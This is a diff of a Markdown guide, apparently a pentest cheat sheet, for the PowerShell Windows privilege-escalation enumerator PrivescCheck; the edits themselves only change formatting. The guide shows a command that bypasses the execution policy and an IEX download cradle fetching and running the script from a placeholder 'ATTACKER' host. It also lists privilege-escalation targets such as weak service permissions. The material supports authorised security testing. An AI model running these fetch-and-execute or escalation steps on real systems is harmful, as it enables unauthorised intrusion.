@@ -17,6 +17,7 @@ PowerShell-native Windows privilege escalation enumeration with readable output 
 ## Why Use It Instead of WinPEAS
 
 Use `PrivescCheck` when:
+
 - a pure PowerShell workflow is preferable
 - dropping EXEs is blocked or high-friction
 - you want structured readable results and HTML reports
@@ -43,7 +44,7 @@ powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"
 ## Enumeration Areas
 
 | Category | What it enumerates |
-|---|---|
+| ---|---|
 | Services | Unquoted paths, weak DACLs, writable binaries |
 | Scheduled Tasks | Writable task scripts, privileged task actions |
 | Registry | AlwaysInstallElevated, autoruns, weak policy settings |
@@ -55,18 +56,21 @@ powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"
 ## Common Workflows
 
 ### Quick low-noise triage
+
 ```powershell
 IEX (New-Object Net.WebClient).DownloadString("http://ATTACKER/PrivescCheck.ps1"); Invoke-PrivescCheck
 # Triage services, tasks, registry, token privileges first
 ```
 
 ### Full report for offline review
+
 ```powershell
 . .\PrivescCheck.ps1
 Invoke-PrivescCheck -Extended -Report privesc_report -Format HTML
 ```
 
 ### Pair with WinPEAS
+
 ```text
 1. Run PrivescCheck first for readable PS-native output
 2. Validate high-confidence findings
